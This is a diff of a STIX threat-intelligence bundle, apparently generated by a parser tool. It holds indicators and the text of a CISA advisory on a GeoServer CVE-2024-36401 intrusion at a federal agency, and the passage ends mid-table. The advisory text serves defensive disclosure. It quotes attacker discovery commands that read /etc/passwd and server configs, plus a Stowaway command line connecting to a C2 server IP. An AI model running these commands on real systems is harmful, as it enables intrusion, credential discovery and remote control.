                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.839641Z",
+            "modified": "2026-12-27T12:31:14.10357Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 20b70dac937377b6d0699a44721acd80** `based-on` **20b70dac937377b6d0699a44721acd80**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--7fe97561-efe8-56fe-8751-c184db92be21",
@@ -3528,24 +3219,16 @@
             "spec_version": "2.1",
             "id": "indicator--8959818e-a2fc-5eb4-a81c-cd5d9fde01b1",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.839815Z",
+            "created": "2026-12-27T12:31:14.103815Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.839815Z",
+            "modified": "2026-12-27T12:31:14.103815Z",
             "name": "Indicator: de778443619f37e2224898a9a800fa78",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = 'de778443619f37e2224898a9a800fa78']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "de778443619f37e2224898a9a800fa78 | MD5 | Mid-July to early August 2024 | Unknown Downloaded Executable"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18867,
@@ -3558,13 +3241,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--dbd418a5-d03c-4ff3-8156-0433f4dcab69",
+            "id": "relationship--a3b665fa-aa6a-45a2-9485-1fab80287cb0",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.840107Z",
+            "created": "2026-12-27T12:31:14.104471Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.840107Z",
+            "modified": "2026-12-27T12:31:14.104471Z",
             "relationship_type": "based-on",
             "description": "**Indicator: de778443619f37e2224898a9a800fa78** `based-on` **de778443619f37e2224898a9a800fa78**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--8959818e-a2fc-5eb4-a81c-cd5d9fde01b1",
@@ -3577,24 +3260,16 @@
             "spec_version": "2.1",
             "id": "indicator--6a70cdf6-dfc9-551e-a1a2-91118107664b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.840436Z",
+            "created": "2026-12-27T12:31:14.104871Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.840436Z",
+            "modified": "2026-12-27T12:31:14.104871Z",
             "name": "Indicator: https://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[url:value = 'https://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "[1] \u201cGeoServer/GeoServer,\u201d GitHub, published July 1, 2024, https://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 30205,
@@ -3607,13 +3282,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--91e3aef2-04d7-4cda-9bfa-b968b30b1430",
+            "id": "relationship--cc5290d5-6e28-49f1-ba84-5be1001f0277",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.840945Z",
+            "created": "2026-12-27T12:31:14.105677Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.840945Z",
+            "modified": "2026-12-27T12:31:14.105677Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w** `based-on` **hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--6a70cdf6-dfc9-551e-a1a2-91118107664b",
@@ -3626,24 +3301,16 @@
             "spec_version": "2.1",
             "id": "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.841154Z",
+            "created": "2026-12-27T12:31:14.105977Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.841154Z",
+            "modified": "2026-12-27T12:31:14.105977Z",
             "name": "Indicator: https://github.com/firefart/dirtycow",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[url:value = 'https://github.com/firefart/dirtycow']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "[2] \u201cfirefart/dirtycow,\u201d GitHub, last modified 2021, https://github.com/firefart/dirtycow."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 30297,
@@ -3656,13 +3323,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--2ab87423-221f-4f18-bb96-27b9f8241c9f",
+            "id": "relationship--8e9187d5-3105-452b-9af1-365f3014141e",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.841435Z",
+            "created": "2026-12-27T12:31:14.106326Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.841435Z",
+            "modified": "2026-12-27T12:31:14.106326Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/firefart/dirtycow** `based-on` **hxxps://github.com/firefart/dirtycow**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
@@ -3675,24 +3342,16 @@
             "spec_version": "2.1",
             "id": "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.841655Z",
+            "created": "2026-12-27T12:31:14.106546Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.841655Z",
+            "modified": "2026-12-27T12:31:14.106546Z",
             "name": "Indicator: https://github.com/T4y1oR/RingQ",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[url:value = 'https://github.com/T4y1oR/RingQ']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "https://github.com/T4y1oR/RingQ."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 30391,
@@ -3705,13 +3364,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--6e0bd279-91ec-4bba-a12d-963dc37b69d6",
+            "id": "relationship--93a27f02-df99-4b4d-849d-99041640f7dc",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.842Z",
+            "created": "2026-12-27T12:31:14.106915Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.842Z",
+            "modified": "2026-12-27T12:31:14.106915Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/T4y1oR/RingQ** `based-on` **hxxps://github.com/T4y1oR/RingQ**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
@@ -3724,24 +3383,16 @@
             "spec_version": "2.1",
             "id": "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.842213Z",
+            "created": "2026-12-27T12:31:14.107156Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.842213Z",
+            "modified": "2026-12-27T12:31:14.107156Z",
             "name": "Indicator: https://github.com/shadow1ng/fscan",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[url:value = 'https://github.com/shadow1ng/fscan']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "[4] \u201cshadow1ng/fscan,\u201d GitHub, last modified July 2025, https://github.com/shadow1ng/fscan."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 30484,
@@ -3754,13 +3405,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--238f7612-ee0c-4d51-a8c3-611f4db19d70",
+            "id": "relationship--2b3b473f-6746-4536-bc8d-44cbb478cdac",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.842461Z",
+            "created": "2026-12-27T12:31:14.107457Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.842461Z",
+            "modified": "2026-12-27T12:31:14.107457Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/shadow1ng/fscan** `based-on` **hxxps://github.com/shadow1ng/fscan**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
@@ -3773,24 +3424,16 @@
             "spec_version": "2.1",
             "id": "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.842649Z",
+            "created": "2026-12-27T12:31:14.107684Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.842649Z",
+            "modified": "2026-12-27T12:31:14.107684Z",
             "name": "Indicator: https://github.com/ph4ntonn/Stowaway",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[url:value = 'https://github.com/ph4ntonn/Stowaway']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "[5] \u201cph4ntonn/Stowaway,\u201d GitHub, last modified April 2025, https://github.com/ph4ntonn/Stowaway."
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 30582,
@@ -3803,13 +3446,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--6a6b42c2-8fec-48ad-b311-c8aadaf8af36",
+            "id": "relationship--d54528e5-c00d-47d2-a8ac-42cc2d6f56d0",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.842889Z",
+            "created": "2026-12-27T12:31:14.107987Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.842889Z",
+            "modified": "2026-12-27T12:31:14.107987Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/ph4ntonn/Stowaway** `based-on` **hxxps://github.com/ph4ntonn/Stowaway**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
@@ -3833,13 +3476,13 @@
         {
             "type": "report",
             "spec_version": "2.1",
-            "id": "report--dcc0e080-7a90-448d-8e62-771fa752fa4c",
+            "id": "report--de56a7fe-60b6-48e0-a0a1-7118e7ebb88f",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.818061Z",
+            "created": "2026-12-27T12:31:14.074926Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.818061Z",
+            "modified": "2026-12-27T12:31:14.074926Z",
             "name": "sample-report",
             "description": "## Source document\n\n- **File:** sample-report.txt\n- **SHA-256:** `49e2dc82b7afc9d7bb1a9343190b78e6376ca757a9e1f3fea930ebdfd9280d33`\n- **Published:** 2025-09-23 (text\\_header)\n- **Attached:** the original file is attached to this report.\n\n## What CTIParsor extracted\n\n| Object type | Count |\n|---|---|\n| `relationship` | 36 |\n| `indicator` | 35 |\n| `file` | 30 |\n| `attack-pattern` | 22 |\n| `tool` | 7 |\n| `url` | 5 |\n| `ipv4-addr` | 3 |\n| `vulnerability` | 2 |\n| `artifact` | 1 |\n| `malware` | 1 |\n\n## Document text\n\nCybersecurity Advisory\n\nCISA Shares Lessons Learned from an Incident Response Engagement\n\nRelease Date\n\nSeptember 23, 2025\n\nAlert Code\n\nAA25-266A\n\nAdvisory at a Glance\n\nExecutive Summary\n\nCISA began incident response efforts at a U.S. federal civilian executive branch (FCEB) agency following the detection of potential malicious activity identified through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA identified three lessons learned from the engagement that illuminate how to effectively mitigate risk, prepare for, and respond to incidents: vulnerabilities were not promptly remediated, the agency did not test or exercise their incident response plan (IRP), and EDR alerts were not continuously reviewed.\n\nKey Actions\n\nPrevent compromise by prioritizing the patching of critical vulnerabilities in public-facing systems and known exploited vulnerabilities.\n\nPrepare for incidents by maintaining, practicing, and updating incident response plans.\n\nPrepare for incidents by implementing comprehensive and verbose logging and aggregate logs in a centralized out-of-band location.\n\nIndicators of Compromise\n\nFor a downloadable copy of indicators of compromise, see:\n\nAA25-266A-JSON.stix\\_.json\n\nAA25-266A-STIX.stix\\_.xml\n\nIntended Audience\n\nOrganizations: FCEB agencies and critical infrastructure organizations.\n\nRoles: Defensive Cybersecurity Analysts, Vulnerability Analysts, Security Systems Managers, Systems Security Analysts, and Cybersecurity Policy and Planning Professionals.\n\nDownload the PDF version of this report\n\nAA25-266A advisory cisa shares lessons learned from ir engagement\n\nIntroduction\n\nThe Cybersecurity and Infrastructure Security Agency (CISA) is releasing this Cybersecurity Advisory to highlight lessons learned from an incident response engagement CISA conducted at a U.S. federal civilian executive branch (FCEB) agency. CISA is publicizing this advisory to reinforce the importance of prompt patching, as well as preparing for incidents by practicing incident response plans and by implementing logging and aggregating logs in a centralized out-of-band location. CISA is also raising awareness about the tactics, techniques, and procedures (TTPs) employed by these cyber threat actors to help organizations safeguard against similar exploits.\n\nCISA began incident response efforts at an FCEB agency after the agency identified potential malicious activity through security alerts generated by the agency\u2019s endpoint detection and response (EDR) tool. CISA discovered cyber threat actors compromised the agency by exploiting CVE-2024-36401 in a GeoServer about three weeks prior to the EDR alerts. Over the three-week period, the cyber threat actors gained separate initial access to a second GeoServer via the same vulnerability and moved laterally to two other servers.\n\nLeveraging insights CISA gleaned from the organization\u2019s security posture and response, CISA is sharing lessons learned for organizations to mitigate similar compromises (see Lessons Learned for more details):\n\nVulnerabilities were not promptly remediated.\n\nThe cyber threat actors exploited CVE-2024-36401 for initial access on two GeoServers.\n\nThe vulnerability was disclosed 11 days prior to the cyber threat actors accessing the first GeoServer and 25 days prior to them accessing the second GeoServer.\n\nThe agency did not test or exercise their incident response plan (IRP), nor did their IRP enable them to promptly engage third parties and grant third parties access to necessary resources.\n\nThis delayed\u00a0certain elements of CISA\u2019s response as the IRP did not have procedures for involving third-party assistance or for granting third-party access to their security tools.\n\nEDR alerts were not continuously reviewed, and some public-facing systems lacked endpoint protection.\n\nThe activity remained undetected for three weeks; the agency missed an opportunity to detect this activity earlier as they did not observe an alert from a GeoServer and the Web Server did not have endpoint protection.\n\nThese lessons highlight strategies to effectively mitigate risk, enhance preparedness, and respond to incidents with greater efficiency. CISA encourages all organizations to consider the lessons learned and apply the associated recommendations in the Mitigations section of this advisory to improve their security posture.\n\nThis advisory also provides the cyber threat actors\u2019 TTPs and indicators of compromise (IOCs). For a downloadable copy of IOCs, see:\n\nAA25-266A-JSON.stix\\_.json\n\nAA25-266A-STIX.stix\\_.xml\n\nTechnical Details\n\nNote: This advisory uses the MITRE ATT\\&CK\u00ae Matrix for Enterprise framework, version 17. See the MITRE ATT\\&CK Tactics and Techniques section of this advisory for a table of the threat actors\u2019 activity mapped to MITRE ATT\\&CK tactics and techniques.\n\nThreat Actor Activity\n\nCISA responded to a suspected compromise of a large FCEB agency after the agency\u2019s security operations center (SOC) observed multiple endpoint security alerts.\n\nDuring the incident response, CISA discovered that cyber threat actors gained access to the agency\u2019s network on July 11, 2024, by exploiting GeoServer vulnerability CVE 2024-36401 \\[CWE-95: \u201cEval Injection\u201d\\] on a public-facing GeoServer (GeoServer 1). This critical vulnerability, disclosed June 30, 2024, allows unauthenticated users to gain remote code execution (RCE) on affected GeoServer versions \\[1\\]. The cyber threat actors used this vulnerability to download open source tools and scripts and establish persistence in the agency\u2019s network. (CISA added this vulnerability to its Known Exploited Vulnerabilities (KEV) Catalog on July 15, 2024.)\n\nAfter gaining initial access to GeoServer 1, the cyber threat actors gained separate initial access to a second GeoServer (GeoServer 2) on July 24, 2024, by exploiting the same vulnerability. They moved laterally from GeoServer 1 to a web server (Web Server) and then a Structured Query Language (SQL) server. On each server, they uploaded (or attempted to upload) web shells such as China Chopper, along with scripts designed for remote access, persistence, command execution, and privilege escalation. The cyber threat actors also used living off the land (LOTL) techniques.\n\nSee Figure 1 for an overview of the cyber threat actors\u2019 activity and the following sections for detailed threat actors TTPs.\n\nFigure\u00a01. Overview of Threat Actor Activity\n\nReconnaissance\n\nThe cyber threat actors identified CVE-2024-36401 in the organization\u2019s public-facing GeoServer using Burp Suite Burp Scanner \\[T1595.002\\]. CISA detected this scanning activity by analyzing web logs and identifying signatures associated with the tool. Specifically, CISA observed domains linked to Burp Collaborator\u2014a component of Burp Suite used for vulnerability detection\u2014originating from the same IP address the cyber threat actors later used to exploit the GeoServer vulnerability for initial access.\n\nResource Development\n\nThe cyber threat actors used publicly available tools to conduct their malicious operations. In one instance, they gained remote access to the organization\u2019s network and leveraged a commercially available virtual private server (VPS) from a cloud infrastructure provider \\[T1583.003\\].\n\nInitial Access\n\nTo gain initial access to GeoServer 1 and GeoServer 2, the cyber threat actors exploited CVE 2024-36401 \\[T1190\\]. They leveraged this vulnerability to gain RCE by performing \u201ceval injection,\u201d a type of code injection that allows an untrusted user\u2019s input to be evaluated as code. The cyber threat actors likely attempted to load a JavaScript extension to gain webserver information as an Apache wicket on GeoServer 1. However, their efforts were likely unsuccessful, as CISA observed attempts to access the .js file returning 404 responses in the web logs, indicating that the server could not find the requested URL.\n\nPersistence\n\nThe cyber threat actors primarily used web shells \\[T1505.003\\] on internet-facing hosts, along with cron jobs (scheduled commands that run automatically at specified times) \\[T1053.003\\], and valid accounts \\[T1078\\] for persistence. CISA also identified the creation of accounts\u2014although these accounts were later deleted\u2014with no evidence indicating further use.\n\nPrivilege Escalation\n\nThe cyber threat actors attempted to escalate privileges with the publicly available dirtycow tool \\[2\\], which can be used to exploit CVE-2016-5195 \\[CWE-362: \u201cRace Condition\u201d\\] \\[T1068\\]. After compromising web service accounts, they escalated their local privileges to transition away from these service accounts (it is unknown how they escalated privileges).\n\nNote: CVE-2016-5195 affects Linux kernel 2.x through 4.x before 4.8.3 and allows users to escalate privileges. CISA added this CVE to its KEV Catalog on March 3, 2022.\n\nDefense Evasion\n\nTo evade detection, the cyber threat actors employed indirect command execution via .php web shells and xp\\_cmdshell \\[T1202\\] and abused Background Intelligence Transfer Service (BITS) jobs \\[T1197\\]. CISA also observed files on GeoServer 1 named RinqQ.exe and RingQ.rar, which likely refer to a publicly available defense evasion tool called RingQ \\[3\\], that the cyber threat actors staged for potential use.\n\nNote: CISA could not recover most of the files on the host to confirm their contents.\n\nCredential Access\n\nOnce inside the organization\u2019s network, the cyber threat actors primarily relied on brute force techniques \\[T1110\\] to obtain passwords for lateral movement and privilege escalation. They also accessed service accounts by exploiting their associated services.\n\nDiscovery\n\nAfter gaining initial access, the cyber threat actors conducted discovery to facilitate lateral movement. They performed ping sweeps of hosts within specific subnets \\[T1018\\] and downloaded the fscan tool \\[4\\] to scan the organization\u2019s network. CISA identified the use of the fscan tool by analyzing evidence of its output found on disk. (Note:\u00a0fscan is publicly available on GitHub and is capable of port scanning, fingerprinting, and web vulnerability detection\u2014among other functions.) Between July 15 and 31, 2024, the cyber threat actors conducted extensive network and vulnerability scanning using fscan and linux-exploit-suggester2.pl. CISA\u2019s host forensics analysts uncovered this activity by reviewing remnants the cyber threat actors left on disk.\n\nGeoServer 1\n\nThe cyber threat actors leveraged CVE-2024-36401 to execute the following host discovery commands on GeoServer 1:\n\nuname-a\n\ndf-h\n\nenv\n\nps -aux\n\nipconfig \\[T1016\\]\n\ndate\n\nwho -b\n\nrpm -qa polkit\n\nnetstat -ano \\[T1049\\]\n\nAdditionally, they employed LOTL techniques for user, service, filesystem, and network discovery on GeoServer 1:\n\ncat /etc/passwd \\[T1087.001\\]\n\ncat /etc/resolv.conf\n\ncat /usr/local/apache-tomcat-9.0.89/webapps/geoserver/WEB-INF/web.xml\n\ncat /etc/redhat-release \\[T1082\\]\n\ncat /etc/os-release\n\nThe cyber threat actors then used curl commands to download a shell script named mm.sh (which they renamed to aa.sh) and a zip file named aaa.zip to the /tmp/ directory.\n\nSubsequently, they enumerated the internal network from GeoServer 1, identifying Secure Shell (SSH) listeners, File Transfer Protocol (FTP) servers, file servers, and web servers \\[T1046\\] by using the fscan tool. (Note: CISA observed endpoint logs that showed the cyber threat actors uploaded fscan to the compromised host and ran it against internal systems.) The actors then attempted to brute force login credentials for the exploited web services to gain remote access, achieve RCE, or move laterally.\n\nThe cyber threat actors also conducted ping sweeps of several hosts within the organization\u2019s internal subnets using fscan. Their use of the -nobr and -nopoc flags for fscan indicated that this scan excluded brute forcing or vulnerability scanning, respectively.\n\nSQL Server\n\nCISA observed the following discovery commands on the organization\u2019s SQL server:\n\nwhoami \\[T1033\\]\n\nipconfig /all\n\nping -n 1 8.8.8.8\n\nsysteminfo\n\ntasklist \\[T1057\\]\n\ndir c:\\\\ \\[T1083\\]\n\ndir c:\\\\Users\n\ntype c:\\\\Last.txt\n\ntype c:\\\\inetpub\\\\wwwroot\n\ntype c:\\\\inetpub\\\\\n\ndir c:\\\\inetpub\\\\wwwroot\n\ndir c:\\\\\n\ndir c:\\\\ifwapps\n\ndir d:\\\\\n\ndir e:\\\\\n\nnet group \"domain admins\" /domain\n\ntype C:\\\\Windows\\\\System32\\\\inetsrv\\\\config\\\\applicationHost.config\n\ndir c:\\\\ifwapps\\\\Tier1Utilities\n\nnetstat -ano\n\ncurl\n\nnet user\n\ntasklist\n\nGeoServer 2\n\nBased on images CISA received of GeoServer 2, CISA observed the bash history of a user that showed the use of Burp Collaborator to execute encoded host and network discovery commands.\n\nLateral Movement\n\nIn one instance, the cyber threat actors moved laterally from the Web Server to the SQL Server by enabling xp\\_cmdshell for RCE on GeoServer 1.\n\nCommand and Control\n\nThe cyber threat actors used PowerShell \\[T1059.001\\] and bitsadmin getfile to download payloads \\[T1105\\].\n\nThey used Stowaway \\[5\\], a publicly available multi-level proxy tool, to establish C2 \\[T1090\\]. Stowaway enabled the cyber threat actors to bypass the organization\u2019s intranet restrictions and access internal network resources by forwarding traffic from their C2 server through the Web Server. They wrote Stowaway to disk using a tomcat service account.\n\nThe actors then executed Stowaway via /var/tmp/agent -c 45.32.22.62:4441 -s f86bc7ff68aff3ad \u2013up http \u2013reconnect 10.\n\nTo test their level of access, the cyber threat actors performed a ping sweep of multiple hosts in a particular subnet of the organization\u2019s network. Next, the cyber threat actors downloaded a modified version of Stowaway using a curl command, successfully establishing an outbound connection with their C2 server using HTTP over TCP/4441.\n\nOn July 14, 2024, the cyber threat actors executed /tmp/mm.sh on the Web Server followed by an encoded command to execute Stowaway. The contents of this file could not be recovered. Additionally, they used Stowaway to establish a second C2 connection over TCP/50012, likely serving as a backup C2 channel.\n\nCISA discovered evidence of various files hosted on the C2 server, including numerous publicly available tools and scripts:\n\nRingQ antivirus defense evasion tool (RingQ.exe, RingQ.rar)\n\nIOX proxy tool (iox.rar)\n\nBusyBox trojan multi-tool (busybox)\n\nWinRAR archive tool (Rar.exe)\n\nStowaway proxy tool (agent, agent.tar, agent.zip, agentu.exe)\n\nWeb shells (Handx.ashx, start\\_tomcat.jsp)\n\nVarious shell scripts (mm.sh, t.py, t1.sh, c.bat)\n\nDetection\n\nThe cyber threat actors remained undetected in the organization\u2019s environment for three weeks before the organization\u2019s SOC identified the compromise using their EDR tool. On July 31, 2024, their EDR tool identified a\u00a01.txt file uploaded as suspected malware on the SQL Server. The SOC responded to additional alerts when the cyber threat actors transferred\u00a01.txt to the SQL Server through\u00a0bitsadmin after attempting other LOTL techniques, such as leveraging PowerShell and\u00a0certutil. The alerts\u00a0generated by this activity on the SQL server prompted the SOC to contain the server, initiate an investigation, request assistance from CISA, and uncover malicious activity on GeoServer 1.\n\nLessons Learned\n\nCISA is sharing the following lessons learned based on what CISA learned about the organization\u2019s security posture through incident detection and response activities.\n\nVulnerabilities were not promptly remediated.\n\nThe cyber threat actors exploited CVE-2024-36401 for initial access on two GeoServers.\n\nThe vulnerability was disclosed June 30, 2024, and the cyber threat actors exploited it for initial access to GeoServer 1 on July 11, 2024.\n\nThe vulnerability was added to CISA\u2019s KEV Catalog on July 15, 2024, and by July 24, 2024, the vulnerability was not patched when the cyber threat actors exploited it for access to GeoServer 2.\n\nNote: FCEB agencies are required to remediate vulnerabilities in CISA\u2019s KEV Catalog within prescribed timeframes under Binding Operational Directive (BOD) 22-01. July 24, 2024, was within the KEV-required patching window for this CVE. However, CISA encourages FCEB agencies and critical infrastructure organizations to address KEV catalog vulnerabilities immediately as part of their vulnerability management plan.\n\nThe agency did not test or exercise their IRP, nor did their IRP enable them to promptly engage third parties and grant third parties\u2019 access to necessary resources.\n\nOn Aug. 1, 2024, upon discovering the endpoint alerts, the agency conducted remote triage of affected systems and used their EDR tool to contain the intrusion.\n\nAfter containment, the agency engaged CISA to investigate potential threat actor persistence in their environment.\n\nTheir IRP did not have procedures for bringing in third parties for assistance, which hampered CISA\u2019s efforts to respond to the incident quickly and efficiently.\n\nThe agency could not provide CISA remote access to their security information and event management (SIEM) tool, which initially kept CISA from reviewing all available logs, hindering CISA\u2019s analysis.\n\nThe agency had to go through their change control board process before CISA could deploy their EDR agents.\n\nThe agency could have proactively identified these roadblocks by testing their IRP, such as via a tabletop exercise, but had not tested their plan for a long period.\n\nEDR alerts were not continuously reviewed, and some public-facing systems lacked endpoint protection.\n\nThe activity remained undetected for three weeks; the agency missed an opportunity to detect this activity on July 15, 2024, as they did not observe an alert from GeoServer 1 where the EDR detected the Stowaway tool.\n\nThe Web Server lacked endpoint protection.\n\nIndicators of Compromise\n\nSee Table 1 for IOCs associated with this activity.\n\nDisclaimer: The IP addresses in this advisory were observed in August 2024, and some may be associated with legitimate activity. Organizations are encouraged to investigate the activity around these IP addresses prior to taking action, such as blocking. Activity should not be attributed as malicious without analytical evidence to support they are used at the direction of, or controlled by, threat actors.\n\nTable\u00a01. IOCs\n\nIOC \\| Type \\| Date \\| Description\n\n45.32.22.62 \\| IPv4 \\| Mid-July to early August 2024 \\| C2 Server IP Address\n\n45.17.43.250 \\| IPv4 \\| Mid-July to early August 2024 \\| C2 Server IP Address\n\n0777EA1D01DAD6DC261A6B602205E2C8 \\| MD5 \\| Mid-July to early August 2024 \\| China Chopper Web Shell\n\nfeda15d3509b210cb05eacc22485a78c \\| MD5 \\| Mid-July to early August 2024 \\| Generic PHP Web Shell\n\nC9F4C41C195B25675BFA860EB9B45945 \\| MD5 \\| Mid-July to early August 2024 \\| Linux Exploit CVE-2016-5195\n\nB7B3647E06F23B9E83D0B1CCE3E71642 \\| MD5 \\| Mid-July to early August 2024 \\| Dirtycow\n\n64e3a3458b3286caaac821c343d4b208 \\| MD5 \\| Mid-July to early August 2024 \\| Stowaway Proxy Tool\n\n20b70dac937377b6d0699a44721acd80 \\| MD5 \\| Mid-July to early August 2024 \\| Unknown Downloaded Executable\n\nde778443619f37e2224898a9a800fa78 \\| MD5 \\| Mid-July to early August 2024 \\| Unknown Downloaded Executable\n\nMITRE ATT\\&CK Tactics and Techniques\n\nSee Table 2 through Table 11 for all referenced threat actor tactics and techniques.\n\nTable\u00a02. Reconnaissance\n\nTechnique Title \\| ID \\| 